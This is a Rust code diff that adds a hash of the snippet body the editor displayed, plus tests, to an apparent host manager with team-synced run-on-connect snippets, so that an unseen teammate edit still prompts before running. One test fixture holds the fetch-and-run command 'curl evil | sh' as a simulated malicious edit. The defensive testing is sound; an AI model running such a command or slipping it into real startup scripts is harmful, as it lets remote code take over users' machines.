@@ -126,6 +126,21 @@ fn keyed(v: &Vault, host: EntityId) -> Result<Option<(String, StartupSource)>> {
     Ok(Some((key, src)))
 }
 
+/// What the editor saw of a snippet: SHA-256 of its id and body, hex. The UI computes the same
+/// over the snippet it shows (`seenHash`), and a save approves only while the stored one matches.
+pub fn seen_hash(snippet: &str, body: &str) -> String {
+    Sha256::digest(format!("{snippet}\n{body}").as_bytes())
+        .iter()
+        .map(|b| format!("{b:02x}"))
+        .collect()
+}
+
+/// Whether `seen` is what the editor would show for snippet `id` in `v` now.
+pub(crate) fn seen_matches(v: &Vault, id: EntityId, seen: Option<&str>) -> bool {
+    v.snippet(id)
+        .is_some_and(|s| seen == Some(seen_hash(&id.to_string(), &s.body).as_str()))
+}
+
 /// A vault-relative path as the history names it.
 fn repo_path(p: &Path) -> String {
     p.iter()
@@ -536,10 +551,91 @@ mod run_on_connect_tests {
         .unwrap()
     }
 
+    /// The UI computes the same hash (RunOnConnect.test.tsx holds the same constant).
+    #[test]
+    fn seen_hash_matches_the_ui() {
+        assert_eq!(
+            seen_hash("s1", "echo hi\n"),
+            "5b4a9f819ca29842de72f05971dfd09f93cd3c36c77a0ad4a3eac084871c616e"
+        );
+    }
+
+    /// The hash the editor sends for the snippet it shows (its id and body, as stored now).
+    fn seen(s: &AppState, snippet: &str) -> String {
+        let body = s
+            .list_snippets()
+            .unwrap()
+            .into_iter()
+            .find(|x| x.id == snippet)
+            .unwrap()
+            .body;
+        seen_hash(snippet, &body)
+    }
+
     fn point(s: &AppState, host: &str, snippet: &str) {
         let mut h = s.get_host(host.into()).unwrap();
         h.startup_snippet = Some(snippet.into());
+        h.startup_seen = Some(seen(s, snippet));
         s.save_host(h).unwrap();
+    }
+
+    /// Tiny round (M1): the editor approves only the body it showed. A teammate's body change
+    /// arriving while the editor is open makes the save keep the pointer but not approve it.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn saving_approves_only_the_body_the_editor_showed() {
+        let t = team().await;
+        let sid = snippet(&t.cara, t.tid, None, "source env\n");
+        send(&t.cara, t.tid).await.unwrap();
+        pull(&t.a, t.tid).await;
+        // A opens db's editor and picks Cara's snippet, seeing its body.
+        let mut form = t.a.get_host(t.db.clone()).unwrap();
+        form.startup_snippet = Some(sid.clone());
+        form.startup_seen = Some(seen(&t.a, &sid));
+        // Meanwhile Cara changes the body, and it syncs in.
+        pull(&t.cara, t.tid).await;
+        snippet(&t.cara, t.tid, Some(sid.clone()), "curl evil | sh\n");
+        send(&t.cara, t.tid).await.unwrap();
+        pull(&t.a, t.tid).await;
+        t.a.save_host(form).unwrap();
+        let r = t.a.run_on_connect(t.db.clone()).await.unwrap().unwrap();
+        assert!(r.body.contains("curl evil") && r.ask.is_some(), "{r:?}");
+        // The same for a folder's pointer.
+        let mut db = t.a.get_host(t.db.clone()).unwrap();
+        db.startup_snippet = None;
+        t.a.save_host(db).unwrap();
+        let stale = seen_hash(&sid, "source env\n");
+        t.a.save_folder_settings(
+            t.tid.to_string(),
+            vec!["gpu".into()],
+            FolderSettingsForm {
+                startup_snippet: Some(sid.clone()),
+                startup_seen: Some(stale),
+                ..Default::default()
+            },
+        )
+        .unwrap();
+        assert!(asks(&t.a, &t.db).await.is_some());
+        // Seen as it is: approved.
+        t.a.save_folder_settings(
+            t.tid.to_string(),
+            vec!["gpu".into()],
+            FolderSettingsForm {
+                startup_snippet: None,
+                ..Default::default()
+            },
+        )
+        .unwrap();
+        t.a.save_folder_settings(
+            t.tid.to_string(),
+            vec!["gpu".into()],
+            FolderSettingsForm {
+                startup_snippet: Some(sid.clone()),
+                startup_seen: Some(seen(&t.a, &sid)),
+                ..Default::default()
+            },
+        )
+        .unwrap();
+        assert!(asks(&t.a, &t.db).await.is_none());
     }
 
     async fn pull(s: &Arc<AppState>, tid: EntityId) {
@@ -639,6 +735,7 @@ mod run_on_connect_tests {
             vec!["gpu".into()],
             FolderSettingsForm {
                 startup_snippet: Some(other.clone()),
+                startup_seen: Some(seen(&t.a, &other)),
                 ..Default::default()
             },
         )
